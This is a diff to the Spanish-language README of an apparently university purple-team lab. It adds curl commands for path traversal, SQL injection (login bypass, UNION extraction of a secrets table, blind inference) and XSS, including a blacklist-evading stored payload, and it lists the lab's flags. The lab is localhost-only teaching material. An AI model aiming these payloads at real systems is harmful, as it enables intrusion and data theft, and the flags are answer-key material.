@@ -129,14 +129,22 @@ curl -s -X POST http://localhost:8080/api/users/login \
 ### Parte 2 (Día 2): UNION-Based & Blind SQLi
 1. **Buscador del directorio (`GET /api/users/search?username=...`)**:
    - **Objetivo del ataque**: Exfiltrar registros de una tabla secundaria oculta (`audit_secrets`, con tokens internos y la flag) combinando resultados con `UNION SELECT` (4 columnas + 1 literal para empatar las 5 columnas de la consulta original):
-   ```text
-   ' UNION SELECT id, code_name, secret_value, classification, 'x' FROM audit_secrets--
+   ```bash
+   curl -s --get "http://localhost:8080/api/users/search" \
+     --data-urlencode "username=' UNION SELECT id, code_name, secret_value, classification, 'x' FROM audit_secrets--"
    ```
    - **Flag UNION**: `FLAG{UNSL_SQLI_UNION_EXTRACTION_2026}`.
 2. **Verificador silencioso (`GET /api/users/check?username=...`)**:
    - **Objetivo del ataque**: Inferir información verdadera o falsa (por ejemplo, confirmar la existencia de usuarios o deducir datos carácter por carácter) observando únicamente la respuesta booleana (`exists: true/false`) cuando el endpoint no devuelve filas ni errores SQL:
-   - Verdadero: `agomez' AND '1'='1`
-   - Falso: `agomez' AND '1'='2`
+   ```bash
+   # Verdadero (exists: true)
+   curl -s --get "http://localhost:8080/api/users/check" \
+     --data-urlencode "username=agomez' AND '1'='1"
+
+   # Falso (exists: false)
+   curl -s --get "http://localhost:8080/api/users/check" \
+     --data-urlencode "username=agomez' AND '1'='2"
+   ```
 
 > **Protección multi-alumno:** Las consultas vulnerables se ejecutan con un usuario H2 de solo lectura (`CIBERLAB_RO`) y `queryTimeout = 2` s, bloqueando sentencias destructivas (`DROP TABLE`, `SHUTDOWN`) y evitando bloqueos del pool.
 
@@ -251,14 +259,20 @@ Al probar nuevamente los payloads en la interfaz web, verás los avisos verdes d
    ```
    - **Flag Red Team**: `FLAG{UNSL_XSS_DOM_INJECTION_ALERT_2026}`.
 2. **XSS Almacenado (`POST /api/profile/notes` y `GET /api/profile/notes`)**:
-   - **Objetivo del ataque**: Evadir el filtro ingenuo de lista negra (`<script`, `<img` y `onerror` se reemplazan por `[filtrado]`) y persistir un payload HTML/JS válido (como `<svg onload=...>` o `<details open ontoggle=...>`) en la base de datos para que se ejecute automáticamente cada vez que se cargue el muro de observaciones. Las notas quedan aisladas por sesión mediante la cabecera `X-Lab-Session` para no afectar a otros estudiantes:
+   - **Objetivo del ataque**: Evadir el filtro ingenuo de lista negra (`<script`, `<img` y `onerror` se reemplazan por `[filtrado]`) y persistir un payload HTML/JS válido (`<details open ontoggle=...>`) en la base de datos para que se ejecute automáticamente cada vez que se cargue el muro de observaciones. Las notas quedan aisladas por sesión mediante la cabecera `X-Lab-Session` para no afectar a otros estudiantes:
    ```bash
+   # Guardar payload persistente
    curl -s -X POST "http://localhost:8080/api/profile/notes" \
      -H "Content-Type: application/json" \
      -H "X-Lab-Session: mi-sesion" \
-     -d '{"author":"Alumno UNSL","content":"<svg onload=\"alert(window.__SIU_DEMO_SESSION__)\">"}'
+     -d '{"author":"Alumno UNSL","content":"<details open ontoggle=\"alert(window.__SIU_DEMO_SESSION__ || '\''XSS'\'')\">"}'
 
+   # Verificar que quedó almacenado en el servidor
    curl -s "http://localhost:8080/api/profile/notes" \
+     -H "X-Lab-Session: mi-sesion"
+
+   # Limpiar notas de la sesión
+   curl -s -X DELETE "http://localhost:8080/api/profile/notes" \
      -H "X-Lab-Session: mi-sesion"
    ```
    - **Flag Red Team**: `FLAG{UNSL_STORED_XSS_PERSISTENT_2026}`.
@@ -291,7 +305,60 @@ Al probar nuevamente en la interfaz web, verás los avisos verdes de **XSS mitig
 
 ---
 
-## 04 // Verificación automatizada
+## 04 // Chuleta rápida de comandos `curl` (Todos los ataques)
+
+### Módulo 1 — Path Traversal (`CWE-22`)
+```bash
+# Listar archivos públicos
+curl -s "http://localhost:8080/api/files/list"
+
+# Explotar Path Traversal hacia confidential/flag.txt
+curl -i "http://localhost:8080/api/files/download?filename=../confidential/flag.txt"
+```
+
+### Módulo 2 — SQL Injection (`CWE-89`)
+```bash
+# 1. Auth Bypass en Login
+curl -s -X POST "http://localhost:8080/api/users/login" \
+  -H "Content-Type: application/json" \
+  -d "{\"username\":\"' OR '1'='1'--\",\"password\":\"x\"}"
+
+# 2. UNION-Based SQLi (extraer tabla audit_secrets)
+curl -s --get "http://localhost:8080/api/users/search" \
+  --data-urlencode "username=' UNION SELECT id, code_name, secret_value, classification, 'x' FROM audit_secrets--"
+
+# 3. Blind SQLi (inferencia booleana)
+curl -s --get "http://localhost:8080/api/users/check" \
+  --data-urlencode "username=agomez' AND '1'='1"
+curl -s --get "http://localhost:8080/api/users/check" \
+  --data-urlencode "username=agomez' AND '1'='2"
+```
+
+### Módulo 3 — Cross-Site Scripting (`CWE-79`)
+```bash
+# 1. XSS Reflejado (ver cabecera X-PurpleTeam-Red-Flag y HTML reflejado)
+curl -i --get "http://localhost:8080/api/profile/greet" \
+  --data-urlencode 'name=<img src=x onerror="alert(window.__SIU_DEMO_SESSION__)">'
+
+# 2. XSS Almacenado (evadir lista negra con <details open ontoggle=...>)
+curl -s -X POST "http://localhost:8080/api/profile/notes" \
+  -H "Content-Type: application/json" \
+  -H "X-Lab-Session: mi-sesion" \
+  -d '{"author":"Alumno UNSL","content":"<details open ontoggle=\"alert(window.__SIU_DEMO_SESSION__ || '\''XSS'\'')\">"}'
+
+# 3. Verificar que el payload quedó almacenado en el servidor
+# (Si guardaste desde la web, reemplazá "mi-sesion" por el valor de localStorage.getItem('unsl_session_id'))
+curl -s "http://localhost:8080/api/profile/notes" \
+  -H "X-Lab-Session: mi-sesion"
+
+# 4. Limpiar las notas almacenadas de esa sesión
+curl -s -X DELETE "http://localhost:8080/api/profile/notes" \
+  -H "X-Lab-Session: mi-sesion"
+```
+
+---
+
+## 05 // Verificación automatizada
 
 Para verificar el baseline o correr las pruebas desde Docker:
 ```bash
